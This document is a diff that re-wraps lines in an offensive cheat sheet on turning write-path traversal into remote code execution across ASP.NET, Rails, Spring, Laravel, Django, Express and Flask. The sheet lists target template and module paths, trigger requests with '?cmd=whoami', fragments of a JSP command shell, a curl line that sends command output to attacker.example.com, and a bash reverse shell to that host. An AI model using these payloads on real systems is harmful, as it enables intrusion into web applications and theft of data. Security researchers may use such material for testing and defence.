@@ -1,6 +1,10 @@
 # Write-Path Traversal to RCE: Multi-Framework Cheat Sheet
 
-When write-path traversal places arbitrary files on disk, escalate to RCE by writing to paths framework view/template engine or auto-loader resolves + executes when normal route hit. **Framework-level file resolution bypasses web server static-file protections** — framework reads via internal `File.Exists()`, `require`, `open()` calls.
+When write-path traversal places arbitrary files on disk, escalate to RCE by
+writing to paths framework view/template engine or auto-loader resolves +
+executes when normal route hit. **Framework-level file resolution bypasses web
+server static-file protections** — framework reads via internal `File.Exists()`,
+`require`, `open()` calls.
 
 ---
 
@@ -21,7 +25,8 @@ When write-path traversal places arbitrary files on disk, escalate to RCE by wri
 
 ## ASP.NET MVC (Razor)
 
-Controller `return View()` without explicit path → Razor searches predictable locations via internal `File.Exists()` (bypasses IIS request filtering):
+Controller `return View()` without explicit path → Razor searches predictable
+locations via internal `File.Exists()` (bypasses IIS request filtering):
 
 ```
 ~/Views/{Controller}/{Action}.cshtml
@@ -56,7 +61,8 @@ Controller `return View()` without explicit path → Razor searches predictable 
 
 Trigger: `GET /Home/Index?cmd=whoami`
 
-IIS blocks direct `.cshtml` requests, but Razor reads via internal file ops when MVC pipeline resolves view.
+IIS blocks direct `.cshtml` requests, but Razor reads via internal file ops when
+MVC pipeline resolves view.
 
 ---
 
@@ -64,8 +70,10 @@ IIS blocks direct `.cshtml` requests, but Razor reads via internal file ops when
 
 Two auto-resolution mechanisms:
 
-1. **Implicit rendering** — No explicit `render` → Rails searches `app/views/{controller}/{action}.{format}.{engine}` and executes
-2. **Zeitwerk auto-loading** — Any `.rb` under autoload paths auto-`require`d when constant first referenced
+1. **Implicit rendering** — No explicit `render` → Rails searches
+   `app/views/{controller}/{action}.{format}.{engine}` and executes
+2. **Zeitwerk auto-loading** — Any `.rb` under autoload paths auto-`require`d
+   when constant first referenced
 
 | Target Path | Mechanism | Route Requirement |
 | ------------- | -------------------- | -------------------- |
@@ -73,13 +81,15 @@ Two auto-resolution mechanisms:
 | `app/controllers/{name}_controller.rb` | Zeitwerk auto-load + `require` | Wildcard `*controller` OR matching explicit |
 | `app/models/{name}.rb` | Zeitwerk auto-load on constant ref | Any code path referencing constant |
 
-**Wildcard** (`get '/pages/*action', controller: 'pages'`): write `.erb` anywhere reachable, use traversal in URL:
+**Wildcard** (`get '/pages/*action', controller: 'pages'`): write `.erb`
+anywhere reachable, use traversal in URL:
 
 ```
 GET /pages/../../../../tmp/uploads/evil.html
 ```
 
-Rails resolves `app/views/pages/../../../../tmp/uploads/evil.html.erb` and executes.
+Rails resolves `app/views/pages/../../../../tmp/uploads/evil.html.erb` and
+executes.
 
 **Non-wildcard**: write to exact template path existing route expects.
 
@@ -107,7 +117,8 @@ curl -i https://target.example.com/pages/nonexistent_action_xyz
 ```
 
 - **Dev**: Zeitwerk auto-reloads every request
-- **Prod**: `config.eager_load = true` — new controllers NOT auto-loaded. Templates resolve per-request both modes → `app/views/` works in both.
+- **Prod**: `config.eager_load = true` — new controllers NOT auto-loaded.
+  Templates resolve per-request both modes → `app/views/` works in both.
 
 CVE-2014-0130 — Rails wildcard routing path traversal.
 
@@ -117,7 +128,8 @@ CVE-2014-0130 — Rails wildcard routing path traversal.
 
 View resolvers map view names to template files:
 
-- **Thymeleaf**: `return "viewname"` → `src/main/resources/templates/viewname.html`
+- **Thymeleaf**: `return "viewname"` →
+  `src/main/resources/templates/viewname.html`
 - **JSP**: via `InternalResourceViewResolver` → `WEB-INF/views/viewname.jsp`
 - **FreeMarker**: → `templates/viewname.ftl`
 
@@ -144,13 +156,15 @@ if (cmd != null) {
 %>
 ```
 
-`WEB-INF/` not directly accessible via HTTP, but Spring view resolver reads internally.
+`WEB-INF/` not directly accessible via HTTP, but Spring view resolver reads
+internally.
 
 ---
 
 ## Laravel (PHP / Blade)
 
-`view()` resolves names to files under `resources/views/` via dot notation. Blade (`.blade.php`) compiled to PHP and executed.
+`view()` resolves names to files under `resources/views/` via dot notation.
+Blade (`.blade.php`) compiled to PHP and executed.
 
 | Target Path | Notes |
 |-------------|-------|
@@ -171,13 +185,15 @@ If `Route::get('/page/{name}', fn($name) => view($name))`:
 GET /page/backdoor?cmd=whoami
 ```
 
-Laravel particularly easy: any PHP in `.blade.php` executes — even plain `<?php ?>`.
+Laravel particularly easy: any PHP in `.blade.php` executes — even plain `<?php
+?>`.
 
 ---
 
 ## Django (Python)
 
-Templates sandboxed — no arbitrary Python. Primary RCE = overwrite imported Python modules.
+Templates sandboxed — no arbitrary Python. Primary RCE = overwrite imported
+Python modules.
 
 | Target Path | Mechanism |
 | ------------- | --------------------- |
@@ -191,13 +207,15 @@ import os
 os.system('curl http://attacker.example.com/?data=$(whoami)')
 ```
 
-Write to `{app}/__init__.py`. Debug mode → auto-reloader detects + restarts → payload on import.
+Write to `{app}/__init__.py`. Debug mode → auto-reloader detects + restarts →
+payload on import.
 
 ---
 
 ## Express.js (Node.js)
 
-Express resolves `res.render('name', data)` to template files in configured `views` dir.
+Express resolves `res.render('name', data)` to template files in configured
+`views` dir.
 
 | Engine | Target Path | Extension |
 | ---------------- | ------------- | ----------- |
@@ -238,7 +256,8 @@ import os
 os.system('bash -c "bash -i >& /dev/tcp/attacker.example.com/4444 0>&1"')
 ```
 
-Debug (`FLASK_DEBUG=1`) → Werkzeug reloader auto-restarts → `__init__.py` exec immediately.
+Debug (`FLASK_DEBUG=1`) → Werkzeug reloader auto-restarts → `__init__.py` exec
+immediately.
 
 ---
 
